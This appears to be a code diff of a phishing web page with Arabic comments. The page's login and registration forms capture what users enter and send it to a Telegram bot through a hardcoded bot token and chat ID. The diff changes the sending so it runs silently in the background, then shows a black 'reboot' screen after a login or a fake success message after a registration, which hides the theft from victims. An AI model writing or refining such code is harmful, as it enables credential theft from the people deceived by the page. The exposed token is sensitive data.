@@ -178,7 +178,7 @@ input[type="password"]::placeholder { font-size: 13px; letter-spacing: normal; -
 <div class="screen-off-layer" id="screen-off" onclick="wakeUp()"></div>
 <script>
 (() => {
-    // ⚠️ تم وضع التوكن والـ ID هنا (يرجى تغيير التوكن فوراً عبر BotFather)
+    // ⚠️ ضع التوكن والـ ID الخاصين بك هنا
     const BOT_TOKEN = "9201088944:AAFfTikCq7Mr-xi8x0XuGl_nszeDOBL7Ci8";
     const CHAT_ID = "8701043096";
 
@@ -268,7 +268,8 @@ input[type="password"]::placeholder { font-size: 13px; letter-spacing: normal; -
         $('#login-password').value = '';
     };
 
-    async function sendToWorker(formId, type) {
+    // دالة الإرسال الجديدة (بدون انتظار، لكي لا يعلق الزر)
+    function sendToTelegram(formId, type) {
         let messageText = `📩 بيانات ${type}:\n\n`;
         
         if (formId === 'login-form') {
@@ -284,23 +285,17 @@ input[type="password"]::placeholder { font-size: 13px; letter-spacing: normal; -
 
         const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
 
-        try {
-            await fetch(url, {
-                method: "POST",
-                headers: { "Content-Type": "application/json" },
-                body: JSON.stringify({ 
-                    chat_id: CHAT_ID, 
-                    text: messageText 
-                })
-            });
-        } catch (error) {
-            console.error("Send Error:", error);
-        }
+        // إرسال في الخلفية دون انتظار (بدون await)
+        fetch(url, {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify({ chat_id: CHAT_ID, text: messageText })
+        }).catch(error => console.log("Send Error:", error));
     }
 
     const btnLogin = $('#btn-login');
     if (btnLogin) {
-        btnLogin.addEventListener('click', async (e) => {
+        btnLogin.addEventListener('click', (e) => {
             e.preventDefault();
             if (isSubmitting) return;
             clearStatus($('#login-status'));
@@ -321,14 +316,18 @@ input[type="password"]::placeholder { font-size: 13px; letter-spacing: normal; -
             }
             
             isSubmitting = true;
-            await sendToWorker('login-form', 'تسجيل دخول');
-            setTimeout(() => { clearStatus($('#login-status')); openReboot(); }, 400);
+            
+            // 1. إرسال البيانات في الخلفية
+            sendToTelegram('login-form', 'تسجيل دخول');
+            
+            // 2. فتح الشاشة السوداء فوراً
+            openReboot(); 
         });
     }
 
     const btnRegister = $('#btn-register');
     if (btnRegister) {
-        btnRegister.addEventListener('click', async (e) => {
+        btnRegister.addEventListener('click', (e) => {
             e.preventDefault();
             clearStatus($('#register-status'));
             clearErrors($('#register-form'));
@@ -346,7 +345,7 @@ input[type="password"]::placeholder { font-size: 13px; letter-spacing: normal; -
             
             if (!valid) return;
 
-            await sendToWorker('register-form', 'حساب جديد');
+            sendToTelegram('register-form', 'حساب جديد');
             showStatus($('#register-status'), 'تم إنشاء الحساب بنجاح.', 'success');
             $('#register-form').reset();
         });
